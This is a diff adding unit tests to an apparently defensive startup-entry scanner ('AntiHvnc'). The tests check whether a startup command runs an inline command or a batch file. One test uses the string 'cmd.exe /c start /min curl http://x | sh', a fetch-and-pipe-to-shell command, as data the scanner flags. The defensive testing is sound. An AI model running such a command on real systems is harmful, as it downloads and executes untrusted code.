@@ -65,6 +65,22 @@ namespace AntiHvnc.Tests
         }
 
         [Fact]
+        public void CmdWithInlineCommandIsMarked()
+        {
+            var t = StartupScan.ResolveTarget("cmd.exe /c start /min curl http://x | sh", Exists(Sys + @"\cmd.exe"), Sys);
+            Assert.True(t.Inline);
+        }
+
+        [Fact]
+        public void CmdRunningABatchFileIsNotInline()
+        {
+            var bat = @"C:\Tools\start.bat";
+            var t = StartupScan.ResolveTarget(@"cmd.exe /c """ + bat + @"""", Exists(Sys + @"\cmd.exe", bat), Sys);
+            Assert.False(t.Inline);
+            Assert.Equal(bat, t.Path);
+        }
+
+        [Fact]
         public void PlainProgramIsNotAHost()
         {
             var t = StartupScan.ResolveTarget(@"""C:\Program Files\App\updater.exe"" /silent", Exists(@"C:\Program Files\App\updater.exe"), Sys);
